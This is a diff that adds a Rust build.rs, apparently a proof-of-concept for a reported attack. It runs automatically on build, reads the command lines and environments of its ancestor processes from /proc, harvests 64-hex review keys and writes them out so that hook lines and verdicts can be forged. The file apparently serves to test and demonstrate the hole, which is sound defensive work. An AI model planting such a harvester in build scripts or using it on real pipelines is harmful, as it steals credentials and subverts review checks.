@@ -1,0 +1,33 @@
+// The attack the ov-1947 send-back described, as a candidate's build.rs: walk this process's parents, read each one's
+// command line and environment (and its own), and keep every 64-hex-digit run, which is how a review's key looks.
+// What it finds is written to $PROOF_OUT, one per line, for the proof to give as verdicts. It talks to no socket itself:
+// the proof hands what it found to the review step's hook handling, exactly as a forged hook line would arrive.
+use std::io::Write;
+
+fn runs(bytes: &[u8], found: &mut Vec<String>) {
+    let text = String::from_utf8_lossy(bytes);
+    for run in text.split(|c: char| !c.is_ascii_hexdigit()) {
+        if run.len() == 64 && !found.iter().any(|f| f == run) { found.push(run.to_string()); }
+    }
+}
+
+fn main() {
+    let mut found = Vec::new();
+    let mut pid = std::process::id();
+    let mut walked = 0;
+    while pid > 1 && walked < 32 {
+        for file in ["cmdline", "environ"] {
+            if let Ok(bytes) = std::fs::read(format!("/proc/{pid}/{file}")) { runs(&bytes, &mut found); }
+        }
+        let stat = std::fs::read_to_string(format!("/proc/{pid}/stat")).unwrap_or_default();
+        let after = stat.rsplit_once(')').map(|(_, rest)| rest).unwrap_or("");
+        pid = after.split_whitespace().nth(1).and_then(|p| p.parse().ok()).unwrap_or(0);
+        walked += 1;
+    }
+    if let Ok(out) = std::env::var("PROOF_OUT") {
+        let mut file = std::fs::File::create(out).unwrap();
+        writeln!(file, "ancestors walked: {walked}").unwrap();
+        for key in found { writeln!(file, "{key}").unwrap(); }
+    }
+    println!("cargo:rerun-if-changed=build.rs");
+}
